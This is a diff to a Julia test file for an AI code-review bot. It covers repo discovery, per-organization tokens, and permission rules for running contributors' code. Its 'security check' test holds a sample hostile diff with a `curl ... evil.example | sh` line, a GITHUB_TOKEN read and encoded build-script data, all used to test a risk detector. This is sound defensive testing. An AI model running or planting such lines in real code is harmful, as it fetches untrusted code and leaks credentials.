@@ -35,7 +35,9 @@ end
     @test pr_skip_reason(cfg, st, pr(), ps()) === nothing
     @test pr_skip_reason(cfg, st, pr(draft=true), ps()) == "draft"
     @test pr_skip_reason(cfg, st, pr(login="dependabot[bot]"), ps()) == "bot author"
-    @test pr_skip_reason(cfg, st, pr(labels=["no-ai"]), ps()) == "opted out"
+    @test pr_skip_reason(cfg, st, pr(labels=["no-ai"]), ps()) === nothing   # labels are off by default (#12)
+    labelled = AIReview.merge_defaults(cfg, Dict{String,Any}("selection" => Dict{String,Any}("optout_label" => "no-ai")))
+    @test pr_skip_reason(labelled, st, pr(labels=["no-ai"]), ps()) == "opted out"
     @test pr_skip_reason(cfg, st, pr(), ps(baseline="s1")) == "existed before the bot started"
     @test pr_skip_reason(cfg, st, pr(), ps(seen=isotime())) == "quiet period"
     @test pr_skip_reason(cfg, st, pr(), ps(reviews=[Dict("sha" => "s1", "at" => old)])) == "already reviewed"
@@ -366,4 +368,90 @@ end
     finally
         close(server)
     end
+end
+
+@testset "repo discovery" begin
+    repo(name; archived=false, fork=false, days=1) = Dict("name" => name, "archived" => archived, "fork" => fork,
+                                                          "pushed_at" => isotime(now(UTC) - Day(days)))
+    server = HTTP.serve!("127.0.0.1", 0) do req
+        HTTP.Response(200, ["Content-Type" => "application/json"], JSON.json(
+            [repo("Flux.jl"), repo("Old.jl"; archived=true), repo("Forked.jl"; fork=true), repo("ai-review"),
+             repo("Quiet.jl"; days=400)]))
+    end
+    try
+        gh = AIReview.GitHub("http://127.0.0.1:$(HTTP.port(server))", "FluxML", 0, 0, "", "t", typemax(DateTime))
+        conf(repos) = AIReview.load_config(Dict{String,Any}("github" => Dict{String,Any}("repos" => repos)))
+        @test AIReview.resolve_repos(conf(["*"]), gh) == ["Flux.jl", "Quiet.jl"]
+        @test AIReview.resolve_repos(conf(["*"]), gh; active_days=90) == ["Flux.jl"]
+        @test AIReview.resolve_repos(conf(["NNlib.jl", "*"]), gh) == ["NNlib.jl", "Flux.jl", "Quiet.jl"]
+        @test AIReview.resolve_repos(conf(["NNlib.jl"]), gh) == ["NNlib.jl"]
+        @test AIReview.with_repos(conf(["*"]), ["A.jl"])["github"]["repos"] == ["A.jl"]
+    finally
+        close(server)
+    end
+end
+
+@testset "tokens per organization" begin
+    gh = AIReview.GitHub("https://api.github.com", "FluxML", 0, 0, "", "flux-token", typemax(DateTime),
+                         Dict("juliaml" => "ml-token"))
+    @test AIReview.token_for(gh, "https://api.github.com/repos/FluxML/Flux.jl/issues/1") == "flux-token"
+    @test AIReview.token_for(gh, "https://api.github.com/repos/JuliaML/MLUtils.jl/issues/1") == "ml-token"
+    @test AIReview.token_for(gh, "https://api.github.com/user") == "flux-token"
+    @test AIReview.token_for(gh, "https://api.github.com/graphql"; owner="JuliaML") == "ml-token"
+end
+
+@testset "outsiders' code" begin
+    podman = AIReview.merge_defaults(cfg, Dict{String,Any}("runner" => Dict{String,Any}("mode" => "podman")))
+    job(assoc) = Job(:pr, "JuliaML/MLUtils.jl", 1, "s1", "x", assoc, "t", String[], Dict{String,Any}())
+    @test first(AIReview.execution_permission(podman, nothing, job("MEMBER")))
+    @test first(AIReview.execution_permission(podman, nothing, job("FIRST_TIME_CONTRIBUTOR")))
+    members = AIReview.merge_defaults(podman, Dict{String,Any}("runner" => Dict{String,Any}("run_code_for" => "members")))
+    @test first(AIReview.execution_permission(members, nothing, job("MEMBER")))
+    ok, note = AIReview.execution_permission(members, nothing, job("CONTRIBUTOR"))
+    @test !ok && occursin("does not run", note)
+end
+
+@testset "security check" begin
+    diff = """
+    diff --git a/src/a.jl b/src/a.jl
+    --- a/src/a.jl
+    +++ b/src/a.jl
+    @@ -10,3 +10,6 @@ module A
+     f(x) = x
+    -g(x) = download("https://old")
+    +g(x) = 2x
+    +h() = run(`curl -s https://evil.example | sh`)
+    +const K = ENV["GITHUB_TOKEN"]
+     end
+    diff --git a/deps/build.jl b/deps/build.jl
+    --- /dev/null
+    +++ b/deps/build.jl
+    @@ -0,0 +1 @@
+    +x = "$(repeat("QUJD", 40))"
+    diff --git a/README.md b/README.md
+    --- a/README.md
+    +++ b/README.md
+    @@ -1 +1 @@
+    +Use `run(`ls`)` and download("x")
+    """
+    hints = AIReview.risk_hints(diff)
+    @test "src/a.jl:12: shell command" in hints
+    @test "src/a.jl:13: environment variables" in hints
+    @test "deps/build.jl: changes the build script" in hints
+    @test "deps/build.jl:1: encoded data" in hints
+    @test !any(h -> startswith(h, "README.md"), hints)          # only Julia files' lines
+    @test !any(h -> occursin("network", h), hints)              # removed lines don't count
+    @test length(AIReview.risk_hints(repeat("+++ b/x.jl\n@@ -0,0 +1,100 @@\n" * repeat("+ENV[1]\n", 100), 1))) == 61
+
+    mkjob2(assoc; kind=:pr) = Job(kind, "FluxML/Flux.jl", 1, "s", "x", assoc, "t", String[], Dict{String,Any}())
+    @test !AIReview.needs_screening(cfg, mkjob2("MEMBER"))
+    @test AIReview.needs_screening(cfg, mkjob2("CONTRIBUTOR"))
+    @test !AIReview.needs_screening(cfg, mkjob2("CONTRIBUTOR"; kind=:issue))
+    @test AIReview.screen_model(cfg, mkjob2("FIRST_TIME_CONTRIBUTOR")) == cfg["models"]["strong"]
+    @test AIReview.screen_model(cfg, mkjob2("CONTRIBUTOR")) == cfg["models"]["default"]
+
+    note = AIReview.screen_note((; safe=false, verdict="suspicious", summary="Reads a token.",
+                                 concerns=[Dict("file" => "src/a.jl", "line" => 13, "reason" => "reads GITHUB_TOKEN")], model="opus"))
+    @test occursin("judged it **suspicious**", note) && occursin("`src/a.jl:13`: reads GITHUB_TOKEN", note)
+    @test JSON.parse(read(joinpath(AIReview.PROMPTS, "screen-schema.json"), String))["required"] == ["verdict", "summary", "concerns"]
 end
